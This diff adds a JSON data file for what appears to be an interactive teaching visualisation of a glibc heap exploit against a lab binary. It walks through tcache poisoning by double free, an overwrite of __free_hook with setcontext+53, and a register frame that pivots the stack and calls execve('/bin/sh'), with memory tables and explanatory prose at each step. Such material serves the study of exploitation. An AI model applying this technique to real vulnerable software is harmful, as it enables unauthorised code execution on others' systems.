@@ -1,0 +1,244 @@
+{
+  "chainLabel": "The free list in this step",
+  "legend": [
+    ["write", "just written"],
+    ["read", "read or called"],
+    ["mark", "in a free list"]
+  ],
+  "sections": [
+    {
+      "title": "Chunk A in the name buffer, after the leak",
+      "rows": [
+        {
+          "key": "a68",
+          "label": "0x602068",
+          "value": "0x501",
+          "note": "<b>size 0x500</b>, fake chunk A"
+        },
+        {
+          "key": "a70",
+          "label": "0x602070",
+          "value": "0x1555551ebca0",
+          "note": "<b>fd</b> → unsorted bin"
+        },
+        {
+          "key": "a78",
+          "label": "0x602078",
+          "value": "0x1555551ebca0",
+          "note": "<b>bk</b> → unsorted bin"
+        },
+        {
+          "key": "ptr",
+          "label": "0x602088",
+          "value": "0x0",
+          "note": "<b>ptr</b>: cleared"
+        }
+      ]
+    },
+    {
+      "title": "Inside A: the chunk with the registers",
+      "rows": [
+        {
+          "key": "re8",
+          "label": "0x6020e8",
+          "value": "0x0",
+          "note": ""
+        },
+        {
+          "key": "rf0",
+          "label": "0x6020f0",
+          "value": "0x0",
+          "note": ""
+        },
+        {
+          "key": "rdi",
+          "label": "0x602158",
+          "value": "0x0",
+          "note": "+0x68"
+        },
+        {
+          "key": "rsi",
+          "label": "0x602160",
+          "value": "0x0",
+          "note": "+0x70"
+        },
+        {
+          "key": "rdx",
+          "label": "0x602178",
+          "value": "0x0",
+          "note": "+0x88"
+        },
+        {
+          "key": "rsp",
+          "label": "0x602190",
+          "value": "0x0",
+          "note": "+0xa0"
+        },
+        {
+          "key": "rip",
+          "label": "0x602198",
+          "value": "0x0",
+          "note": "+0xa8"
+        }
+      ]
+    },
+    {
+      "title": "libc, offset from its base",
+      "rows": [
+        {
+          "key": "hook",
+          "label": "+0x3ed8e8",
+          "value": "0x0",
+          "note": "<b>__free_hook</b>"
+        }
+      ]
+    },
+    {
+      "title": "Free lists: the first entry",
+      "rows": [
+        {
+          "key": "t80",
+          "label": "[0x80]",
+          "note": "empty"
+        },
+        {
+          "key": "uns",
+          "label": "unsorted",
+          "value": "0x602060",
+          "note": "fake chunk A"
+        }
+      ]
+    }
+  ],
+  "phases": [
+    {
+      "label": "__free_hook",
+      "tone": "info",
+      "steps": [
+        {
+          "label": "poison",
+          "title": "Poison [0x80] with __free_hook",
+          "code": "ptr = malloc(0x70)        <b>; cut from A: 0x602070</b>\nfree(ptr); free(ptr)\nptr = malloc(0x70)        <b>; p64(__free_hook)</b>",
+          "values": [
+            ["next", "__free_hook", true],
+            ["frees used", "7 of 8", true]
+          ],
+          "body": "This is the same step as in the first trace. tcache <code>[0x80]</code> is empty, so <code>malloc</code> cuts the chunk from the front of A.",
+          "chain": [
+            {
+              "label": "[0x80]",
+              "sub": "count 1"
+            },
+            {
+              "label": "chunk",
+              "sub": "0x602070"
+            },
+            {
+              "label": "__free_hook",
+              "sub": "0x1555551ed8e8",
+              "tone": "danger"
+            }
+          ],
+          "tags": {
+            "a70": "ptr"
+          },
+          "set": {
+            "a68": ["0x81", "size 0x80, cut from A"],
+            "a70": ["0x1555551ed8e8", "<b>next</b> → __free_hook"],
+            "a78": ["0x1555551ec0d0", "old list pointer"],
+            "ptr": ["0x602070", "<b>ptr</b> → 0x602070"],
+            "re8": ["0x481", "size 0x480, the rest of A"],
+            "rf0": ["0x1555551ebca0", "fd → unsorted bin"],
+            "t80": ["0x602070", "count 1: chunk → <b>__free_hook</b>"],
+            "uns": ["0x6020e0", "the rest of A"]
+          }
+        },
+        {
+          "label": "hook",
+          "title": "__free_hook = setcontext+53",
+          "code": "malloc(0x70)              <b>; 0x602070 again</b>\nptr = malloc(0x70)        <b>; __free_hook</b>\nread_str(ptr, 0x60)       <b>; p64(setcontext + 53)</b>",
+          "values": [
+            ["__free_hook", "setcontext+53", true],
+            ["ptr", "__free_hook", true]
+          ],
+          "body": "<code>setcontext</code> loads the registers from the struct at <code>rdi</code>. In a free hook, <code>rdi</code> is the chunk that we free.",
+          "mark": ["re8", "rf0"],
+          "tags": {
+            "hook": "ptr"
+          },
+          "set": {
+            "a70": ["\"deadbeef\"", "data"],
+            "ptr": ["0x1555551ed8e8", "<b>ptr</b> → __free_hook"],
+            "hook": ["0x155554e520a5", "<b>hook</b> = <b>setcontext+53</b>"],
+            "t80": [null, "count −1: empty"]
+          }
+        }
+      ]
+    },
+    {
+      "label": "Registers",
+      "tone": "success",
+      "steps": [
+        {
+          "label": "frame",
+          "title": "malloc(0xf0, frame): write the registers",
+          "code": "ptr = malloc(0xf0)        <b>; cut from A: 0x6020f0</b>\nread_str(ptr, 0xe0)       <b>; 0xb0 bytes</b>",
+          "values": [
+            ["ptr", "0x6020f0", true],
+            ["rip field", "execve", true],
+            ["rdi field", "\"/bin/sh\"", true]
+          ],
+          "body": "The chunk now has the value of each register. We need five of them, and <code>rsi</code> and <code>rdx</code> stay 0.",
+          "tags": {
+            "rf0": "ptr"
+          },
+          "set": {
+            "ptr": ["0x6020f0", "<b>ptr</b> → the struct"],
+            "re8": ["0x101", "size 0x100, cut from A"],
+            "rf0": ["0x0", "the struct starts here"],
+            "rdi": ["0x155554fb3e9a", "+0x68: <b>rdi</b> = \"/bin/sh\""],
+            "rsp": ["0x602800", "+0xa0: <b>rsp</b>, in .bss"],
+            "rip": ["0x155554ee4e30", "+0xa8: <b>rip</b> = execve"],
+            "rsi": ["0x0", "+0x70: <b>rsi</b> = NULL", true],
+            "rdx": ["0x0", "+0x88: <b>rdx</b> = NULL", true],
+            "uns": ["0x6021e0", "the rest of A"]
+          }
+        },
+        {
+          "label": "load",
+          "title": "free(ptr): load the registers",
+          "code": "setcontext+53:            <b>; rdi = 0x6020f0</b>\n  mov  rsp, [rdi+0xa0]    <b>; 0x602800</b>\n  mov  rcx, [rdi+0xa8]\n  push rcx                <b>; execve</b>\n  mov  rsi, [rdi+0x70]\n  mov  rdx, [rdi+0x88]\n  mov  rdi, [rdi+0x68]    <b>; the last one</b>\n  ret",
+          "values": [
+            ["rip", "setcontext+53", true],
+            ["rdi", "0x6020f0"],
+            ["frees used", "8 of 8", true]
+          ],
+          "body": "The stack moves to <code>0x602800</code>, and the new <code>rip</code> is pushed there. <code>rdi</code> is loaded last, because it is the address of the struct.",
+          "read": ["hook", "rdi", "rsi", "rdx", "rsp", "rip"],
+          "tags": {
+            "rf0": "ptr"
+          },
+          "set": {}
+        },
+        {
+          "label": "shell",
+          "title": "ret: execve(\"/bin/sh\", NULL, NULL)",
+          "code": "ret                       <b>; pops execve</b>\nexecve(\"/bin/sh\", NULL, NULL)",
+          "values": [
+            ["rip", "execve", true],
+            ["rdi", "0x155554fb3e9a", true],
+            ["rsi", "0", true],
+            ["rdx", "0", true],
+            ["rsp", "0x602800", true]
+          ],
+          "body": "<code>ret</code> takes the address that <code>setcontext</code> pushed. All three arguments are ready.",
+          "read": ["rdi", "rsi", "rdx", "rip"],
+          "tags": {
+            "rf0": "ptr"
+          },
+          "set": {}
+        }
+      ]
+    }
+  ]
+}
